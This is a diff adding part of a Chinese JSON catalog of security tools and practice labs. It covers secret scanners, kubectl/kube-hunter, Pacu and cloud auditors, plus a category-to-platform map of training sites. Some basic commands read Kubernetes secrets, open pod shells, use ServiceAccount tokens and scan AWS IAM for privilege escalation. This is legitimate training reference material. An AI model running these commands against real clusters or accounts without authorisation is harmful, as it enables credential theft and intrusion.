+      "interfacing": "gitleaks 非常适合作为 pre-commit 钩子或 CI 卡点，能够结合信息熵与规则匹配遍历全部提交历史；TruffleHog 的 --only-verified 选项则会向对应服务商主动核验凭据有效性，大幅压低误报率。推荐双管齐下：用 gitleaks 保证覆盖广度，用 TruffleHog 确认在用活密。",
+      "docs": [
+        {
+          "name": "gitleaks 说明文档（README）",
+          "url": "https://github.com/gitleaks/gitleaks"
+        },
+        {
+          "name": "TruffleHog 官方文档",
+          "url": "https://github.com/trufflesecurity/trufflehog"
+        }
+      ]
+    },
+    {
+      "id": "kube-security",
+      "name": "kubectl / kube-hunter",
+      "url": "https://kubernetes.io/docs/reference/kubectl/",
+      "icon": "si:kubernetes",
+      "category": "cloud",
+      "summary": "kubectl 是 Kubernetes 官方 API 客户端，用于枚举与操控集群资源；kube-hunter 则从攻击者视角主动探测集群中可利用的安全隐患与漏洞。",
+      "install": "kubectl：Arch 下执行 `sudo pacman -S kubectl`。kube-hunter：执行 `pipx install kube-hunter`（该项目已归档但仍可正常使用）。",
+      "basics": [
+        {
+          "title": "检查当前主体权限",
+          "command": "kubectl auth can-i --list"
+        },
+        {
+          "title": "枚举集群核心资源",
+          "command": "kubectl get pods,secrets,serviceaccounts -A"
+        },
+        {
+          "title": "读取指定 Secret 内容",
+          "command": "kubectl get secret <name> -o jsonpath='{.data}'"
+        },
+        {
+          "title": "进入目标 Pod 交互式终端",
+          "command": "kubectl exec -it <pod> -- /bin/sh"
+        },
+        {
+          "title": "远程探测集群安全隐患",
+          "command": "kube-hunter --remote <api-server>"
+        }
+      ],
+      "interfacing": "获取容器内的 ServiceAccount 令牌（/var/run/secrets/...）后，配合 kubectl 即可验证集群内访问权限，并通过 `auth can-i --list` 摸清权限边界。kube-hunter 可枚举暴露组件、端口及已知弱点；如需深入剖析 RBAC 与提权路径，可结合面向 K8s 的 BloodHound 式图谱分析工具。务必严守授权范围，仅测试归属自己的集群。",
+      "docs": [
+        {
+          "name": "kubectl 参考手册",
+          "url": "https://kubernetes.io/docs/reference/kubectl/"
+        },
+        {
+          "name": "kube-hunter 项目主页",
+          "url": "https://github.com/aquasecurity/kube-hunter"
+        }
+      ]
+    },
+    {
+      "id": "pacu",
+      "name": "Pacu",
+      "url": "https://github.com/RhinoSecurityLabs/pacu",
+      "icon": "lucide:cloud",
+      "category": "cloud",
+      "summary": "面向 AWS 攻防演练的云上漏洞利用框架（风格类似 Metasploit），支持在目标 AWS 账户内枚举云服务、发掘权限提升路径并利用错误配置。",
+      "install": "通过 `pipx install pacu` 安装，需提前为目标账户配置好 AWS 访问凭据（例如通过 AWS CLI 完成配置）。",
+      "basics": [
+        {
+          "title": "启动 Pacu",
+          "command": "pacu"
+        },
+        {
+          "title": "导入 AWS 访问密钥",
+          "command": "import_keys --all   # or set_keys"
+        },
+        {
+          "title": "列出或搜索模块",
+          "command": "ls   # and: search privesc"
+        },
+        {
+          "title": "枚举当前账户与权限",
+          "command": "run iam__enum_permissions"
+        },
+        {
+          "title": "扫描 IAM 权限提升路径",
+          "command": "run iam__privesc_scan"
+        }
+      ],
+      "interfacing": "基于已掌握的 AWS 凭据（访问密钥或接管角色）开展工作。模块按云服务划分命名空间（iam__、ec2__、s3__），枚举结果会自动持久化至会话数据库以供后续链式利用。建议与 ScoutSuite/Prowler 配合：先做安全态势审计，再用 Pacu 实施主动利用验证。仅限对已获授权的账户进行测试。",
+      "docs": [
+        {
+          "name": "Pacu Wiki 手册",
+          "url": "https://github.com/RhinoSecurityLabs/pacu/wiki"
+        }
+      ]
+    },
+    {
+      "id": "cloud-audit",
+      "name": "ScoutSuite / Prowler",
+      "url": "https://github.com/nccgroup/ScoutSuite",
+      "icon": "lucide:cloud",
+      "category": "cloud",
+      "summary": "多云安全态势审计工具：ScoutSuite 可针对 AWS、Azure、GCP 生成直观的错误配置 HTML 报告；Prowler 则内置数百项核查规则，并与 CIS 等主流合规基准一一映射。",
+      "install": "分别执行 `pipx install scoutsuite` 与 `pipx install prowler` 安装；二者均复用本机已配置的云厂商凭据（AWS CLI、az、gcloud）。",
+      "basics": [
+        {
+          "title": "使用 ScoutSuite 审计 AWS",
+          "command": "scout aws"
+        },
+        {
+          "title": "使用 ScoutSuite 审计 Azure/GCP",
+          "command": "scout azure --cli   # or: scout gcp --user-account"
+        },
+        {
+          "title": "使用 Prowler 评估 AWS 安全态势",
+          "command": "prowler aws"
+        },
+        {
+          "title": "使用 Prowler 执行指定合规基准核查",
+          "command": "prowler aws --compliance cis_2.0_aws"
+        },
+        {
+          "title": "使用 Prowler 审计 Azure",
+          "command": "prowler azure --az-cli-auth"
+        }
+      ],
+      "interfacing": "两者均通过读取云服务商凭据运行，需具备只读或安全审计角色权限。ScoutSuite 输出可交互浏览的 HTML 报告；Prowler 支持 JSON/CSV/HTML 多格式导出，并将风险项自动映射至 CIS 等合规框架。可先借助二者排查防御薄弱环节，再用 Pacu 对暴露出的缺口进行主动攻防验证。",
+      "docs": [
+        {
+          "name": "ScoutSuite Wiki 手册",
+          "url": "https://github.com/nccgroup/ScoutSuite/wiki"
+        },
+        {
+          "name": "Prowler 官方文档",
+          "url": "https://docs.prowler.com/"
+        }
+      ]
+    }
+  ],
+  "practice_by_category": {
+    "sqli": [
+      {
+        "name": "PortSwigger：SQL 注入专题实验",
+        "url": "https://portswigger.net/web-security/sql-injection",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "Root-Me Web 服务端（SQL 注入）挑战",
+        "url": "https://www.root-me.org/en/Challenges/Web-Server/",
+        "platform": "root-me"
+      },
+      {
+        "name": "OWASP Juice Shop（注入类靶场挑战）",
+        "url": "https://owasp.org/www-project-juice-shop/",
+        "platform": "juice-shop"
+      },
+      {
+        "name": "DVWA SQL 注入演练模块",
+        "url": "https://github.com/digininja/DVWA",
+        "platform": "dvwa"
+      }
+    ],
+    "xss": [
+      {
+        "name": "PortSwigger：跨站脚本（XSS）专题实验",
+        "url": "https://portswigger.net/web-security/cross-site-scripting",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "OWASP Juice Shop（XSS 靶场挑战）",
+        "url": "https://owasp.org/www-project-juice-shop/",
+        "platform": "juice-shop"
+      },
+      {
+        "name": "DVWA XSS 演练模块",
+        "url": "https://github.com/digininja/DVWA",
+        "platform": "dvwa"
+      }
+    ],
+    "csrf": [
+      {
+        "name": "PortSwigger：跨站请求伪造（CSRF）专题实验",
+        "url": "https://portswigger.net/web-security/csrf",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "DVWA CSRF 演练模块",
+        "url": "https://github.com/digininja/DVWA",
+        "platform": "dvwa"
+      }
+    ],
+    "ssrf": [
+      {
+        "name": "PortSwigger：服务端请求伪造（SSRF）专题实验",
+        "url": "https://portswigger.net/web-security/ssrf",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PayloadsAllTheThings：SSRF 利用速查手册",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Request%20Forgery",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "xxe": [
+      {
+        "name": "PortSwigger：XXE 外部实体注入专题实验",
+        "url": "https://portswigger.net/web-security/xxe",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PayloadsAllTheThings：XXE 利用速查手册",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XXE%20Injection",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "ssti": [
+      {
+        "name": "PortSwigger：服务端模板注入（SSTI）专题实验",
+        "url": "https://portswigger.net/web-security/server-side-template-injection",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PayloadsAllTheThings：SSTI 利用速查手册",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Template%20Injection",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "deserialization": [
+      {
+        "name": "PortSwigger：不安全反序列化专题实验",
+        "url": "https://portswigger.net/web-security/deserialization",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PentesterLab 反序列化专项练习",
+        "url": "https://pentesterlab.com/exercises",
+        "platform": "pentesterlab"
+      }
+    ],
+    "command-injection": [
+      {
+        "name": "PortSwigger：操作系统命令注入专题实验",
+        "url": "https://portswigger.net/web-security/os-command-injection",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "DVWA 命令注入演练模块",
+        "url": "https://github.com/digininja/DVWA",
+        "platform": "dvwa"
+      },
+      {
+        "name": "PayloadsAllTheThings：命令注入利用速查手册",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "path-traversal": [
+      {
+        "name": "PortSwigger：路径遍历专题实验",
+        "url": "https://portswigger.net/web-security/file-path-traversal",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PayloadsAllTheThings：目录遍历利用速查手册",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Directory%20Traversal",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "file-upload": [
+      {
+        "name": "PortSwigger：文件上传漏洞专题实验",
+        "url": "https://portswigger.net/web-security/file-upload",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PayloadsAllTheThings：不安全文件上传速查手册",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Upload%20Insecure%20Files",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "auth-bypass": [
+      {
+        "name": "PortSwigger：身份认证漏洞专题实验",
+        "url": "https://portswigger.net/web-security/authentication",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "OverTheWire：Natas（服务端 Web 安全通关赛）",
+        "url": "https://overthewire.org/wargames/natas/",
+        "platform": "overthewire"
+      }
+    ],
+    "idor": [
+      {
+        "name": "PortSwigger：访问控制与越权（IDOR）专题实验",
+        "url": "https://portswigger.net/web-security/access-control",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "OWASP Juice Shop（失效访问控制挑战）",
+        "url": "https://owasp.org/www-project-juice-shop/",
+        "platform": "juice-shop"
+      }
+    ],
+    "open-redirect": [
+      {
+        "name": "PortSwigger：DOM 型开放重定向专题实验",
+        "url": "https://portswigger.net/web-security/dom-based/open-redirection",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "PayloadsAllTheThings：开放重定向利用速查手册",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Open%20Redirect",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "prototype-pollution": [
+      {
+        "name": "PortSwigger：原型链污染专题实验",
+        "url": "https://portswigger.net/web-security/prototype-pollution",
+        "platform": "portswigger-academy"
+      }
+    ],
+    "request-smuggling": [
+      {
+        "name": "PortSwigger：HTTP 请求走私专题实验",
+        "url": "https://portswigger.net/web-security/request-smuggling",
+        "platform": "portswigger-academy"
+      }
+    ],
+    "web": [
+      {
+        "name": "PortSwigger Web Security Academy（全套 Web 安全实验）",
+        "url": "https://portswigger.net/web-security/all-labs",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "OWASP Juice Shop（现代 Web 漏洞综合靶场）",
+        "url": "https://owasp.org/www-project-juice-shop/",
+        "platform": "juice-shop"
+      },
+      {
+        "name": "Root-Me Web 客户端挑战",
+        "url": "https://www.root-me.org/en/Challenges/Web-Client/",
+        "platform": "root-me"
+      },
+      {
+        "name": "OverTheWire：Natas（服务端 Web 安全通关赛）",
+        "url": "https://overthewire.org/wargames/natas/",
+        "platform": "overthewire"
+      }
+    ],
+    "info-disclosure": [
+      {
+        "name": "PortSwigger：敏感信息泄露专题实验",
+        "url": "https://portswigger.net/web-security/information-disclosure",
+        "platform": "portswigger-academy"
+      },
+      {
+        "name": "CyberDefenders 蓝队实战实验",
+        "url": "https://cyberdefenders.org/blueteam-ctf-challenges/",
+        "platform": "cyberdefenders"
+      }
+    ],
+    "crypto": [
+      {
+        "name": "CryptoHack 现代密码学挑战",
+        "url": "https://cryptohack.org/challenges/",
+        "platform": "cryptohack"
+      },
+      {
+        "name": "Root-Me 密码分析挑战",
+        "url": "https://www.root-me.org/en/Challenges/Cryptanalysis/",
+        "platform": "root-me"
+      },
+      {
+        "name": "OverTheWire：Krypton（基础密码学通关赛）",
+        "url": "https://overthewire.org/wargames/krypton/",
+        "platform": "overthewire"
+      },
+      {
+        "name": "picoCTF（密码学专项练习）",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      }
+    ],
+    "weak-crypto": [
+      {
+        "name": "CryptoHack（RSA / 椭圆曲线加密攻击题集）",
+        "url": "https://cryptohack.org/challenges/",
+        "platform": "cryptohack"
+      },
+      {
+        "name": "Root-Me 密码分析挑战",
+        "url": "https://www.root-me.org/en/Challenges/Cryptanalysis/",
+        "platform": "root-me"
+      }
+    ],
+    "pwn": [
+      {
+        "name": "pwn.college 道场（系统安全与二进制利用训练）",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      },
+      {
+        "name": "pwnable.tw 进阶二进制利用挑战",
+        "url": "https://pwnable.tw/challenge/",
+        "platform": "pwnable"
+      },
+      {
+        "name": "Exploit Education：Phoenix（内存破坏漏洞靶机）",
+        "url": "https://exploit.education/phoenix/",
+        "platform": "exploit-education"
+      },
+      {
+        "name": "picoCTF（二进制漏洞利用专项练习）",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      }
+    ],
+    "buffer-overflow": [
+      {
+        "name": "Exploit Education：Phoenix（内存破坏漏洞靶机）",
+        "url": "https://exploit.education/phoenix/",
+        "platform": "exploit-education"
+      },
+      {
+        "name": "OverTheWire：Narnia（基础二进制漏洞通关赛）",
+        "url": "https://overthewire.org/wargames/narnia/",
+        "platform": "overthewire"
+      },
+      {
+        "name": "pwn.college（内存安全漏洞模块）",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      }
+    ],
+    "use-after-free": [
+      {
+        "name": "pwn.college（堆漏洞利用模块）",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      },
+      {
+        "name": "pwnable.tw 进阶二进制利用挑战",
+        "url": "https://pwnable.tw/challenge/",
+        "platform": "pwnable"
+      }
+    ],
+    "format-string": [
+      {
+        "name": "Exploit Education：Phoenix（格式化字符串漏洞关卡）",
+        "url": "https://exploit.education/phoenix/",
+        "platform": "exploit-education"
+      },
+      {
+        "name": "pwn.college 道场（二进制漏洞利用训练）",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      }
+    ],
+    "integer-overflow": [
+      {
+        "name": "Exploit Education：Phoenix（内存破坏漏洞靶机）",
+        "url": "https://exploit.education/phoenix/",
+        "platform": "exploit-education"
+      },
+      {
+        "name": "pwn.college 道场（二进制漏洞利用训练）",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      }
+    ],
+    "kernel": [
+      {
+        "name": "pwn.college（内核安全专题模块）",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      }
+    ],
+    "sandbox-escape": [
+      {
+        "name": "GTFOBins（受限 Shell 逃逸速查库）",
+        "url": "https://gtfobins.github.io/",
+        "platform": "gtfobins"
+      },
+      {
+        "name": "pwn.college 道场（沙箱逃逸与系统安全训练）",
+        "url": "https://pwn.college/dojos",
+        "platform": "pwn-college"
+      }
+    ],
+    "reverse": [
+      {
+        "name": "Root-Me 逆向破解挑战",
+        "url": "https://www.root-me.org/en/Challenges/Cracking/",
+        "platform": "root-me"
+      },
+      {
+        "name": "pwnable.kr（二进制与逆向闯关靶场）",
+        "url": "https://pwnable.kr/play.php",
+        "platform": "pwnable"
+      },
+      {
+        "name": "picoCTF（逆向工程专项练习）",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      },
+      {
+        "name": "Exploit Education：Phoenix（内存破坏与逆向靶机）",
+        "url": "https://exploit.education/phoenix/",
+        "platform": "exploit-education"
+      }
+    ],
+    "forensics": [
+      {
+        "name": "CyberDefenders 蓝队取证实战实验",
+        "url": "https://cyberdefenders.org/blueteam-ctf-challenges/",
+        "platform": "cyberdefenders"
+      },
+      {
+        "name": "Blue Team Labs Online（蓝队在线实战靶场）",
+        "url": "https://blueteamlabs.online/home/challenges",
+        "platform": "btlo"
+      },
+      {
+        "name": "Root-Me 电子取证挑战",
+        "url": "https://www.root-me.org/en/Challenges/Forensic/",
+        "platform": "root-me"
+      },
+      {
+        "name": "picoCTF（电子取证专项练习）",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      }
+    ],
+    "network": [
+      {
+        "name": "Root-Me 网络协议与流量挑战",
+        "url": "https://www.root-me.org/en/Challenges/Network/",
+        "platform": "root-me"
+      },
+      {
+        "name": "CyberDefenders（PCAP 流量调查分析）",
+        "url": "https://cyberdefenders.org/blueteam-ctf-challenges/",
+        "platform": "cyberdefenders"
+      }
+    ],
+    "stego": [
+      {
+        "name": "picoCTF（取证与隐写专项练习）",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      },
+      {
+        "name": "Root-Me 隐写术挑战",
+        "url": "https://www.root-me.org/en/Challenges/Steganography/",
+        "platform": "root-me"
+      }
+    ],
+    "osint": [
+      {
+        "name": "Root-Me 开源情报（OSINT）挑战",
+        "url": "https://www.root-me.org/en/Challenges/OSINT/",
+        "platform": "root-me"
+      },
+      {
+        "name": "picoCTF（综合技能与 OSINT 类练习）",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      }
+    ],
+    "misc": [
+      {
+        "name": "picoCTF（综合技能专项练习）",
+        "url": "https://play.picoctf.org/practice",
+        "platform": "picoctf"
+      },
+      {
+        "name": "Root-Me 编程与脚本挑战",
+        "url": "https://www.root-me.org/en/Challenges/Programming/",
+        "platform": "root-me"
+      }
+    ],
+    "linux-privesc": [
+      {
+        "name": "OverTheWire：Bandit（Linux 命令行与安全基础通关赛）",
+        "url": "https://overthewire.org/wargames/bandit/",
+        "platform": "overthewire"
+      },
+      {
+        "name": "Exploit Education：Nebula（Linux 本地提权靶机）",
+        "url": "https://exploit.education/nebula/",
+        "platform": "exploit-education"
+      },
+      {
+        "name": "GTFOBins（Linux 二进制程序提权速查库）",
+        "url": "https://gtfobins.github.io/",
+        "platform": "gtfobins"
+      },
+      {
+        "name": "HackTheBox Starting Point（新手起步靶机）",
+        "url": "https://app.hackthebox.com/starting-point",
+        "platform": "hackthebox"
+      }
+    ],
+    "windows-privesc": [
+      {
+        "name": "LOLBAS（Windows 离地攻击二进制程序速查库）",
+        "url": "https://lolbas-project.github.io/",
+        "platform": "lolbas"
+      },
+      {
+        "name": "HackTheBox Academy：Windows 权限提升课程",
+        "url": "https://academy.hackthebox.com/path/preview/penetration-tester",
+        "platform": "hackthebox-academy"
+      },
+      {
+        "name": "TryHackMe Offensive Pentesting（进攻性渗透测试学习路线）",
+        "url": "https://tryhackme.com/path/outline/pentesting",
+        "platform": "tryhackme"
+      }
+    ],
+    "privesc": [
+      {
+        "name": "GTFOBins（Linux 提权速查库）",
+        "url": "https://gtfobins.github.io/",
+        "platform": "gtfobins"
+      },
+      {
+        "name": "LOLBAS（Windows 离地攻击速查库）",
+        "url": "https://lolbas-project.github.io/",
+        "platform": "lolbas"
+      },
+      {
+        "name": "VulnHub（从零到 Root 实战虚拟机靶场）",
+        "url": "https://www.vulnhub.com/",
+        "platform": "vulnhub"
+      }
+    ],
+    "active-directory": [
+      {
+        "name": "HackTheBox Academy：Penetration Tester（渗透测试工程师学习路线）",
+        "url": "https://academy.hackthebox.com/path/preview/penetration-tester",
+        "platform": "hackthebox-academy"
+      },
+      {
+        "name": "TryHackMe Offensive Pentesting（进攻性渗透测试学习路线）",
+        "url": "https://tryhackme.com/path/outline/pentesting",
+        "platform": "tryhackme"
+      },
+      {
+        "name": "HackTheBox Pro Labs（企业内网与域攻防专业实验室）",
+        "url": "https://www.hackthebox.com/hacker/pro-labs",
+        "platform": "hackthebox"
+      },
+      {
+        "name": "OffSec Proving Grounds（OSCP 同源风格实战靶机）",
+        "url": "https://www.offsec.com/labs/",
+        "platform": "offsec-proving-grounds"
+      }
+    ],
+    "rce": [
+      {
+        "name": "Vulhub 一键复现 CVE 漏洞环境",
+        "url": "https://github.com/vulhub/vulhub",
+        "platform": "vulhub"
+      },
+      {
+        "name": "Vulnerability-Lab 漏洞公告与复现案例",
+        "url": "https://www.vulnerability-lab.com/show.php?cat=webapp",
+        "platform": "vulnerability-lab"
+      }
+    ],
+    "cms": [
+      {
+        "name": "Vulhub（常见 CMS 历史 CVE 复现环境）",
+        "url": "https://github.com/vulhub/vulhub",
+        "platform": "vulhub"
+      },
+      {
+        "name": "VulnHub（CMS 主题实战靶机）",
+        "url": "https://www.vulnhub.com/",
+        "platform": "vulnhub"
+      }
+    ],
+    "supply-chain": [
+      {
+        "name": "Vulhub（如 Log4Shell 等供应链漏洞复现环境）",
+        "url": "https://github.com/vulhub/vulhub",
+        "platform": "vulhub"
+      },
+      {
+        "name": "Vulnerability-Lab 漏洞公告与复现案例",
+        "url": "https://www.vulnerability-lab.com/",
+        "platform": "vulnerability-lab"
+      }
+    ],
+    "cloud": [
+      {
+        "name": "HackTricks Cloud（云安全攻防知识库）",
+        "url": "https://cloud.hacktricks.wiki/en/index.html",
+        "platform": "hacktricks"
+      },
+      {
+        "name": "HackTheBox Pro Labs（云环境攻防主题实验室）",
+        "url": "https://www.hackthebox.com/hacker/pro-labs",
+        "platform": "hackthebox"
+      }
+    ],
+    "containers": [
+      {
+        "name": "Vulhub（容器与 Docker 相关 CVE 复现环境）",
+        "url": "https://github.com/vulhub/vulhub",
+        "platform": "vulhub"
+      },
+      {
+        "name": "HackTricks Cloud（Kubernetes 与容器安全指南）",
+        "url": "https://cloud.hacktricks.wiki/en/index.html",
+        "platform": "hacktricks"
+      }
+    ],
+    "mobile-android": [
+      {
+        "name": "HackTheBox Academy（移动安全专题模块）",
+        "url": "https://academy.hackthebox.com",
+        "platform": "hackthebox-academy"
+      },
+      {
+        "name": "Root-Me Android 与应用系统挑战",
+        "url": "https://www.root-me.org/en/Challenges/App-System/",
+        "platform": "root-me"
+      }
+    ],
+    "wireless": [
+      {
+        "name": "TryHackMe（学习路线中的无线安全房间）",
+        "url": "https://tryhackme.com",
+        "platform": "tryhackme"
+      },
+      {
+        "name": "HackTheBox Academy（无线与网络安全模块）",
+        "url": "https://academy.hackthebox.com",
+        "platform": "hackthebox-academy"
+      }
+    ],
+    "email": [
+      {
+        "name": "LetsDefend SOC 分析师路线（钓鱼邮件分析）",
+        "url": "https://letsdefend.io/path/soc-analyst-learning-path",
+        "platform": "letsdefend"
+      },
+      {
+        "name": "Blue Team Labs Online（钓鱼攻击事件调查）",
+        "url": "https://blueteamlabs.online/home/challenges",
+        "platform": "btlo"
+      }
+    ],
+    "ics-scada": [
+      {
+        "name": "MITRE ATT&CK for ICS（工控系统威胁矩阵）",
+        "url": "https://attack.mitre.org/matrices/ics/",
+        "platform": "mitre-attack"
+      }
+    ],
+    "dos": [
+      {
+        "name": "Vulhub（拒绝服务相关 CVE 复现环境）",
+        "url": "https://github.com/vulhub/vulhub",
+        "platform": "vulhub"
+      }
+    ],
+    "code-injection": [
+      {
+        "name": "PentesterLab 代码注入与 Web 安全练习",
+        "url": "https://pentesterlab.com/exercises",
+        "platform": "pentesterlab"
+      },
+      {
+        "name": "PayloadsAllTheThings（各类注入 Payload 速查手册）",
+        "url": "https://github.com/swisskyrepo/PayloadsAllTheThings",
+        "platform": "payloadsallthethings"
+      }
+    ],
+    "hardcoded-creds": [
+      {
+        "name": "gitleaks / TruffleHog（密钥扫描靶标与实战演练）",
+        "url": "https://github.com/gitleaks/gitleaks",
+        "platform": "vulhub"
+      },
+      {
+        "name": "Root-Me（凭据泄露类挑战）",
+        "url": "https://www.root-me.org/en/Challenges/Web-Server/",
+        "platform": "root-me"
+      }
+    ]
+  }
+}
